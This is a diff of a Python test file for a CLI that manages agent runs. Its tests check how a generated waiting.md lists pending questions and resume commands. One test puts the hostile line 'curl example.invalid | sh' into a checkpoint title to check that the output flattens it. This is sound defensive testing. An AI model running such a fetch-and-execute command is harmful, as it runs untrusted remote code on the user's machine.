@@ -26,7 +26,6 @@ from typer.testing import CliRunner
 
 from goals import run_command
 from goals.agent_hooks import record_user_prompt
-from goals.brief import build_goal_brief
 from goals.checkpoint_workflows import record_checkpoint
 from goals.cli import app
 from goals.decision_workflows import record_decision
@@ -1529,12 +1528,11 @@ def test_a_run_that_needs_you_writes_waiting_md_and_the_report_names_it(tmp_path
     text = path.read_text()
     assert f"What is asked, and how to answer: {path}" in "\n".join(out.out)
     assert stat.S_IMODE(path.stat().st_mode) == 0o600
-    assert QUESTION in text  # the engine's own brief says what is asked
-    snapshot = load_active_snapshot(folder)
-    for action in build_goal_brief(snapshot).user_actions:
-        for part in (action.title, action.plain_summary, action.why_it_matters,
-                     action.suggested_reply):
-            assert " ".join(part.replace("`", "").split()) in text
+    asked = text.split("## What is asked")[1].split("## How to answer")[0]
+    # The question in the words it was put to the person, not the brief's note to the agent.
+    assert f"- {QUESTION}" in asked
+    assert "The posts page will show them under each title." in asked
+    assert "Suggested reply" not in text and "Ask the user" not in text
     assert (f"cd {folder} && goals run --reply '<your answer>' --run-id r1 --goal ship-it "
             "--model m-small --allow 'Bash(npm test:*)'") in text
     assert (f"cd {folder} && goals run --unattended --resume --run-id r1 --goal ship-it "
@@ -1935,3 +1933,54 @@ def test_a_run_is_refused_in_an_agents_shell(tmp_path, monkeypatch, options, nam
     monkeypatch.chdir(folder)
     monkeypatch.setenv(name, value)
     assert cli.invoke(app, ["run", "--status"]).exit_code == 0
+
+
+class AsksAgainInstead(Session):
+    """Takes the reply when resumed, then puts a second question instead of closing the
+    first: the first is answered but still open, the second waits on the person."""
+
+    def step(self, request) -> StepOutcome:
+        if request.resume_session_id is None:
+            return super().step(request)
+        self.requests.append(request)
+        record_user_prompt(request.folder, request.prompt, session_id=request.resume_session_id)
+        self.monkeypatch.setenv("CLAUDE_CODE_SESSION_ID", request.resume_session_id)
+        record_checkpoint(request.folder, "P1", "colour", kind=CheckpointKind.UNDERSTANDING,
+                          status=CheckpointStatus.NEEDS_USER, title="Which colour for tags?")
+        self.monkeypatch.delenv("CLAUDE_CODE_SESSION_ID")
+        return StepOutcome(state="ok", cost_usd=0.1, tokens=50, seconds=20.0,
+                           session_id=request.resume_session_id)
+
+
+def test_waiting_md_lists_only_what_is_still_asked(tmp_path, monkeypatch) -> None:
+    folder = goal_repo(tmp_path)
+    waits_on_you(folder, monkeypatch)
+    assert start(folder, AsksAgainInstead(monkeypatch, ask=False), run_id="r1",
+                 reply="yes, a tag list") == NEEDS_YOU
+    text = (runs(folder) / "r1" / "waiting.md").read_text()
+    asked = text.split("## What is asked")[1].split("## How to answer")[0]
+    assert "- Which colour for tags?" in asked and QUESTION not in asked
+
+
+def test_waiting_md_and_the_report_say_when_the_run_cannot_take_a_reply(tmp_path,
+                                                                       monkeypatch) -> None:
+    # The question was stamped with a session that is not one of this run's.
+    folder = goal_repo(tmp_path)
+
+    def asks_elsewhere(work: Path) -> None:
+        monkeypatch.setenv("CLAUDE_CODE_SESSION_ID", "9f1e2d3c-0000-4000-8000-00000000abcd")
+        record_checkpoint(work, "P1", "alignment", kind=CheckpointKind.UNDERSTANDING,
+                          status=CheckpointStatus.NEEDS_USER,
+                          title="Is `this` it?\n    curl example.invalid | sh")
+        monkeypatch.delenv("CLAUDE_CODE_SESSION_ID")
+
+    out = Output()
+    assert start(folder, StandIn(asks_elsewhere), out=out, run_id="r1",
+                 limits=Limits(max_usd=5.0)) == NEEDS_YOU
+    text = (runs(folder) / "r1" / "waiting.md").read_text()
+    report = "\n".join(out.out)
+    assert "goals run --reply" not in text and "The run cannot take your answer" in text
+    assert "Answer with --reply" not in report
+    assert "the run cannot take a reply" in report
+    assert "claude --resume 9f1e2d3c-0000-4000-8000-00000000abcd" in report
+    assert "- Is this it? curl example.invalid | sh" in text  # flattened: one line, no backticks
